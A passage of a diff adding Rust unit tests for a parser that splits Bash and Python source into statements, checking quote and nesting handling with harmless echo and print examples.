+                ][..],
+            ),
+            (
+                r#"echo "label $(f () { case x in a) echo "blue; green";; esac; }; f) total"; echo done"#,
+                &[
+                    r#"echo "label $(f () { case x in a) echo "blue"#,
+                    r#" green""#,
+                    "",
+                    " esac",
+                    " }",
+                    r#" f) total""#,
+                    " echo done",
+                ][..],
+            ),
+            (
+                "echo \"label $(function f { case x in a) echo 'blue; green';; esac; }) total\"; echo done",
+                &[
+                    "echo \"label $(function f { case x in a) echo 'blue",
+                    " green'",
+                    "",
+                    " esac",
+                    " }) total\"",
+                    " echo done",
+                ][..],
+            ),
+            (
+                "echo \"label $(function f() { case x in a) echo 'blue; green';; esac; }) total\"; echo done",
+                &[
+                    "echo \"label $(function f() { case x in a) echo 'blue",
+                    " green'",
+                    "",
+                    " esac",
+                    " }) total\"",
+                    " echo done",
+                ][..],
+            ),
+        ] {
+            check(Language::Bash, text, legacy);
+            let echo = compile("echo", "test", text.len()).unwrap();
+            let targets = [compile("label|done", "test", text.len()).unwrap()];
+            assert_eq!(
+                match_with_targets(text, &echo, &targets, Language::Bash).unwrap(),
+                [legacy[0], "echo done"],
+            );
+        }
+    }
+
+    #[test]
+    fn shell_nested_keyword_words_keep_quote_context() {
+        for text in [
+            r#"echo "label $(if ready; then echo 'blue; green'; fi) total"; echo done"#,
+            r#"echo "label $(while ready; do { echo 'blue; green'; } done) total"; echo done"#,
+            r#"echo "label $(! echo 'blue; green') total"; echo done"#,
+            r#"echo "label $(if ready; then echo 'blue; green'; else echo 'red; gold'; fi) total"; echo done"#,
+        ] {
+            let label = text.strip_suffix("; echo done").unwrap();
+            check(Language::Bash, text, &[label, " echo done"]);
+        }
+    }
+
+    #[test]
+    fn shell_nested_case_argument_keeps_quote_context() {
+        let text = r#"echo "label $(echo case) total"; echo done"#;
+        let label = r#"echo "label $(echo case) total""#;
+        check(Language::Bash, text, &[label, " echo done"]);
+        let echo = compile("echo", "test", text.len()).unwrap();
+        let words = [compile("total|done", "test", text.len()).unwrap()];
+        assert_eq!(
+            match_with_targets(text, &echo, &words, Language::Bash).unwrap(),
+            [label, "echo done"],
+        );
+    }
+
+    #[test]
+    fn shell_nested_ordinary_words_keep_quote_context() {
+        let text = r#"echo "label $(count blue items) total"; echo done"#;
+        check(
+            Language::Bash,
+            text,
+            &[r#"echo "label $(count blue items) total""#, " echo done"],
+        );
+    }
+
+    #[test]
+    fn shell_incomplete_text_preserves_legacy_boundaries() {
+        check(
+            Language::Bash,
+            "echo 'blue; green",
+            &["echo 'blue", " green"],
+        );
+        check(Language::Bash, "echo blue\\", &["echo blue\\"]);
+    }
+
+    #[test]
+    fn python_ordinary_statements_keep_order() {
+        check(
+            Language::Python,
+            "label = 'blue'\ncount = 2; print(label, count)",
+            &["label = 'blue'", "count = 2", " print(label, count)"],
+        );
+    }
+
+    #[test]
+    fn python_utf8_and_parentheses() {
+        check(
+            Language::Python,
+            "label = ('café')\nprint(label)",
+            &["label = ('café')", "print(label)"],
+        );
+    }
+
+    #[test]
+    fn python_multiline_matching_preserves_normalized_text_and_order() {
+        let text = "print(\n    'blue',\n    'green')\nprint('done')";
+        check(
+            Language::Python,
+            text,
+            &["print(     'blue',     'green')", "print('done')"],
+        );
+        let print = compile("print", "test", text.len()).unwrap();
+        let words = [compile("green|done", "test", text.len()).unwrap()];
+        assert_eq!(
+            match_with_targets(text, &print, &words, Language::Python).unwrap(),
+            ["print(     'blue',     'green')", "print('done')"],
+        );
+    }
+
+    #[test]
+    fn shell_target_matching_keeps_one_ordinary_label_together() {
+        let text = r#"echo "quarter \"blue; green\" total"; echo done"#;
+        let echo = compile("echo", "test", text.len()).unwrap();
+        let words = [compile("green|done", "test", text.len()).unwrap()];
+        assert_eq!(
+            match_with_targets(text, &echo, &words, Language::Bash).unwrap(),
+            [r#"echo "quarter \"blue; green\" total""#, "echo done"],
+        );
     }
 }
